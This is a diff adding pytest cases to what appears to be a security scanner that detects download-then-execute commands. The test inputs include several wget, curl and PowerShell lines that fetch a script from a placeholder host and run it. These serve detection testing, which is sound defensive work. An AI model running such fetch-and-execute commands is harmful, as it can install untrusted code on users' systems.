@@ -496,3 +496,61 @@ def test_hidden_characters_in_file_names_are_reported(tool, tmp_path, capsys):
     code, report, _ = scan(tool, capsys, root)
     assert code == 1 and "hidden_unicode" in rules(report)
     assert "file name" in first(report, "hidden_unicode")["detail"]
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "wget https://example.test/install.sh && sh install.sh",
+        "wget https://example.test/install.sh\nbash install.sh",
+        "curl -fsSLO https://example.test/install.sh && sh install.sh",
+        "curl -O https://example.test/install.sh\nsh ./install.sh",
+        "curl --remote-name https://example.test/tools/install.sh?x=1 && bash install.sh",
+        "iwr https://example.test/a.ps1 -OutFile a.ps1; .\\a.ps1",
+        "iwr https://example.test/a.ps1 -OutFile a.ps1; & .\\a.ps1",
+        "Invoke-WebRequest https://example.test/a.ps1 -OutFile a.ps1\npwsh -File a.ps1",
+    ],
+)
+def test_downloads_saved_under_a_default_name_and_then_run_are_reported(
+    tool, tmp_path, capsys, text
+):
+    code, report, _ = scan_text(tool, capsys, tmp_path, f"Run this:\n{text}\n")
+    assert code == 1, text
+    assert "download_execute" in rules(report), text
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "wget https://example.test/install.sh && cat install.sh",
+        "curl -o a.txt https://example.test/a && sh other.sh",
+        "curl https://example.test/install.sh\nsh install.sh",
+        "wget https://example.test/notes.txt\npython3 notes_check.py",
+    ],
+)
+def test_running_a_different_file_than_the_download_is_not_reported(
+    tool, tmp_path, capsys, text
+):
+    code, report, _ = scan_text(tool, capsys, tmp_path, f"Run this:\n{text}\n")
+    assert code == 0, (text, report)
+
+
+@pytest.mark.parametrize(
+    "build",
+    [
+        lambda: "curl " + "|a/" * 20000 + "\n",
+        lambda: "uv run " * 30000 + "\n",
+        lambda: "curl -o a " * 2000 + "\n",
+        lambda: "".join(
+            f"curl -o f{n}.sh https://example.test/{n}\n" for n in range(2000)
+        ),
+        lambda: "pip install " + "a;" * 50000 + "\n",
+    ],
+)
+def test_adversarial_input_scans_in_bounded_time(tool, tmp_path, capsys, build):
+    import time
+
+    text = build()
+    started = time.perf_counter()
+    scan_text(tool, capsys, tmp_path, text)
+    assert time.perf_counter() - started < 5, "scan time grew faster than the input"
